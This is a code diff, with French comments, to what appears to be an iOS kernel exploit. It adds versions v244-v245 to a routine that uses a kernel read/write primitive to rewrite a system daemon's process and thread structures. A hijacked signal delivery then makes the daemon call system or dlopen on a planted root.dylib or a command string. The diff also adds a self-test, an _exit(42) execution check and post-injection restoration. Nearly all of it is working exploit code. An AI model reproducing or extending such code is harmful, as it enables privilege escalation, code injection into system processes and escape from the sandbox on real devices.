@@ -24,6 +24,36 @@
 #import <crt_externs.h>
 #import <notify.h>
 
+// v244 : l'auto-test de la geometrie.  La fonction de capture est le
+// trampoline : le noyau l'entre avec x0 = ps_sigact (l'adresse de la charge
+// utile).  Elle journalise la chaine lue en x0, en x0-8 et en x0+8, puis
+// termine le fil (un vrai trampoline ferait le sigreturn).
+static char gCapture[128];
+static uint64_t gCaptureX0 = 0;
+static volatile int gCaptureDone = 0;
+static int sPipe[2] = {-1, -1};
+static volatile int sFilPret = 0;
+
+__attribute__((noinline, used))
+void terminus_capture(uint64_t x0) {
+    gCaptureX0 = x0;
+    memset(gCapture, 0, sizeof(gCapture));
+    memcpy(gCapture, (const void *)x0, 24);
+    memcpy(gCapture + 32, (const void *)(x0 - 8), 24);
+    memcpy(gCapture + 64, (const void *)(x0 + 8), 24);
+    gCaptureDone = 1;
+    pthread_exit(NULL);
+}
+
+static void *terminus_fil_attente(void *arg) {
+    sFilPret = 1;
+    char c = 0;
+    ssize_t n = read(sPipe[0], &c, 1);
+    (void)n;
+    return NULL;
+}
+
+
 // v178 : capture des 29 registres du cadre de signal, sans rien restaurer.
 static volatile uint64_t v178Regs[29];
 static volatile uint64_t v178SP, v178PC, v178MCtx, v178Neon;
@@ -2079,6 +2109,17 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
+        // v244 : le fil d'auto-test, bloque dans read() sur un tube.  Il n'est
+        // cree que si KRW_SELFTEST est defini.
+        if (getenv("KRW_SELFTEST")) {
+            if (pipe(sPipe) == 0) {
+                pthread_t th;
+                if (pthread_create(&th, NULL, terminus_fil_attente, NULL) == 0) {
+                    for (int i = 0; i < 50 && !sFilPret; i++) usleep(100000);
+                }
+            }
+        }
+
         // ===== S42 (v228) : armement de la cible, 20 chargements ANE =====
         //
         // v223 a mesure dans NOTRE processus :
@@ -2147,8 +2188,13 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             NSString *tmpCourt = [NSTemporaryDirectory()
                 stringByReplacingOccurrencesOfString:@"/private"
                                           withString:@""];
-            NSString *dylibCourt = [tmpCourt
+            // v244 : a la racine du conteneur (78 caracteres, 10 qwords)
+            NSString *dylibCourt = [[NSTemporaryDirectory()
+                stringByDeletingLastPathComponent]
                 stringByAppendingPathComponent:@"r"];
+            dylibCourt = [dylibCourt
+                stringByReplacingOccurrencesOfString:@"/private"
+                                          withString:@""];
             {
                 NSString *srcDylib = [[[NSBundle mainBundle] bundlePath]
                     stringByAppendingPathComponent:@"root.dylib"];
@@ -2163,6 +2209,9 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             // sans KRW_CMD : le chemin de la preuve pour creat, celui de
             // la dylib pour dlopen
             BOOL trampDlopen = (strcmp(trampName, "dlopen") == 0);
+            // v245 : _exit(42) pour confirmer l'execution du code dans
+            // le daemon.  Aucun bac a sable ne bloque _exit (SYS_exit).
+            BOOL trampExit = (strcmp(trampName, "_exit") == 0);
             const char *cmdEnv = getenv("KRW_CMD");
             NSString *cmdPath = (cmdEnv && cmdEnv[0])
                 ? [NSString stringWithUTF8String:cmdEnv]
@@ -2300,7 +2349,8 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             // ---------- 1) la cible ----------
             const char *pidEnv = getenv("KRW_TARGET_PID");
             const char *nameEnv = getenv("KRW_TARGET_NAME");
-            int tpid = pidEnv ? atoi(pidEnv) : 110;
+            int tpid = pidEnv ? atoi(pidEnv)
+                : (getenv("KRW_SELFTEST") ? getpid() : 110);
             if (nameEnv && nameEnv[0]) {
                 // v235 : la cible par nom.  proc_listallpids / proc_name
                 // sont des appels de l'espace utilisateur : aucune
@@ -2372,6 +2422,10 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             // (368).  Choisir le fil par indice economise 6 operations
             // ANE : le budget est de ~41 par run.
             const char *filEnv = getenv("KRW_FIL");
+            // v244 : KRW_SYSCALL prefere un appel systeme donne (3 = read
+            // pour le fil d'auto-test).
+            const char *sysEnv = getenv("KRW_SYSCALL");
+            int sysPref = sysEnv ? atoi(sysEnv) : -1;
             int filPref = filEnv ? atoi(filEnv) : -1;
             uint64_t bU = 0, bTh = 0, bSaved = 0;
             uint32_t bState = 0;
@@ -2482,6 +2536,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     // fil eligible.
                     if (bU != 0 && sysno != 368) continue;
                     if (bU != 0 && sysno == 368 && bSys == 368) continue;
+                    if (sysPref >= 0 && sysno != sysPref) continue;
                     if (sysno == 410 || sysno == -999) continue;
                     bU = u;
                     bTh = th;
@@ -2615,7 +2670,9 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     // v243 : la fenetre x[18..28] du contexte sauvegarde
                     // atterrit en mcontext + 18*8 = frameSP + 0x130
                     // (mcontext est a frameSP + 0xa0, mesure du fork).
-                    payloadAddr = frameSP + 0x130;
+                    // v244 : la fenetre x[18..28].  MESURE sur notre appareil (v175inj) :
+                    // mctx = frameSP + 0x90, donc x18 = frameSP + 0x120 (le fork, lui, a 0xa0).
+                    payloadAddr = frameSP + 0x120;
                 } else {
                     [self writeRunLog:@"S42_REJET cadre invalide"];
                     canInject = NO;
@@ -2641,6 +2698,13 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 } else {
                     s42++;
                 }
+            }
+            // v244 : un trampoline introuvable (dlsym NULL) ferait sauter
+            // le fil a l'adresse 0 : on refuse d'armer.
+            if (sy == NULL) {
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S42_REJET trampoline %s introuvable", trampName]];
+                canInject = NO;
             }
             uint64_t q0 = 0, q1 = 0;
             if (canInject) {
@@ -2678,7 +2742,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 if (sW(dp + 0x550, n550) == KRWStatusOK) wProc++;
                 s42 += 2;
                 wTramp = sW(trampAddr, systemAddr);
-                wAct = sW(actAddr, payloadAddr);
+                wAct = sW(actAddr, trampExit ? 42ULL : payloadAddr);
                 s42 += 2;
                 if ((thMask & bit) != 0) {
                     wMasq = sW(bU + 0xf8, maskWord & ~bitw);
@@ -2707,7 +2771,8 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             const char *cmd = cmdPath.fileSystemRepresentation;
             size_t cmdLen = strlen(cmd);
             int nq = (int)((cmdLen + 1 + 7) / 8);
-            if (nq > 11) nq = 11;      // 88 octets : x[18..28]
+            if (trampExit) { nq = 0; nCopies = 0; }
+            else if (nq > 11) nq = 11;      // 88 octets : x[18..28]
             uint64_t payload[32];
             memset(payload, 0, sizeof(payload));
             for (int c = 0; c < nCopies; c++) {
@@ -2741,6 +2806,13 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 nPost |= notify_post("com.apple.system.powerstate");
                 [self writeRunLog:[NSString stringWithFormat:
                     @"S42_REVEIL notify_post=%u", nPost]];
+                // v244 : en auto-test, le reveil est notre ecriture dans
+                // le tube : le fil d'auto-test se reveille de read().
+                if (getenv("KRW_SELFTEST") && sPipe[1] >= 0) {
+                    ssize_t nw = write(sPipe[1], "x", 1);
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"S44_REVEIL tube=%zd", nw]];
+                }
                 if (wP < total || wS != KRWStatusOK || wA != KRWStatusOK) {
                     [self writeRunLog:@"S42_RAFALE_INCOMPLETE"];
                     canInject = NO;
@@ -2805,7 +2877,59 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             [self writeRunLog:[NSString stringWithFormat:
                 @"S42_WAKE_FIN posts=%u livre=%d ops=%d", wakePosts,
                 delivered, s42]];
+            // v244 : le resultat de l'auto-test
+            if (getenv("KRW_SELFTEST")) {
+                for (int i = 0; i < 50 && !gCaptureDone; i++) {
+                    usleep(100000);
+                }
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S44_CAPTURE fait=%d x0=%#llx "
+                    @"en_x0=[%.24s] en_x0_m8=[%.24s] en_x0_p8=[%.24s]",
+                    gCaptureDone, gCaptureX0, gCapture, gCapture + 32,
+                    gCapture + 64]];
+            }
+            // ---------- 8) la restauration ----------
+            // v244 : le run v243 a montre que laisser le daemon arme le fait
+            // tomber : une livraison ulterieure utilise une adresse de cadre
+            // perimee.  On remet les champs dans leur etat d'origine.
+            if (!trampExit && ok && dp && safe(dp) && bU != 0 && bTh != 0) {
+                int rW = 0;
+                if (sW(actAddr, 0) == KRWStatusOK) rW++;
+                if (sW(trampAddr, 0) == KRWStatusOK) rW++;
+                uint64_t r548 = (uint64_t)(pMask | bit) |
+                                ((uint64_t)(pIgnore | bit) << 32);
+                uint64_t r550 = (uint64_t)(pCatch & ~bit) |
+                                ((uint64_t)pSiglist << 32);
+                if (sW(dp + 0x548, r548) == KRWStatusOK) rW++;
+                if (sW(dp + 0x550, r550) == KRWStatusOK) rW++;
+                if (safe(bU + 0xf0)) {
+                    if (sW(bU + 0xf0, sigWord & ~bitw) == KRWStatusOK) rW++;
+                    if (sW(bU + 0xf8, maskWord | bitw) == KRWStatusOK) rW++;
+                }
+                if (safe(bTh + 0x430)) {
+                    if (sW(bTh + 0x430, bAst & ~(astBSD << 32)) ==
+                        KRWStatusOK) rW++;
+                }
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S42_RESTORE ecrits=%d/7", rW]];
+            }
             usleep(2000000);
+
+            // ---------- v245 : recheck PID ----------
+            // Si le daemon est mort, sa structure proc est liberee.
+            // Le PID a cette adresse sera 0, different, ou illisible.
+            if (dp && safe(dp)) {
+                uint64_t pidWord = 0;
+                if (sR(dp + 0x60, &pidWord, 4) == KRWStatusOK) {
+                    s42++;
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"S42_PID_APRES proc=%#llx pid=%u",
+                        dp, (uint32_t)(pidWord & 0xffffffffULL)]];
+                } else {
+                    [self writeRunLog:
+                        @"S42_PID_APRES lecture_echouee=1 (proc liberee ?)"];
+                }
+            }
 
             // ---------- 7) la preuve ----------
             {
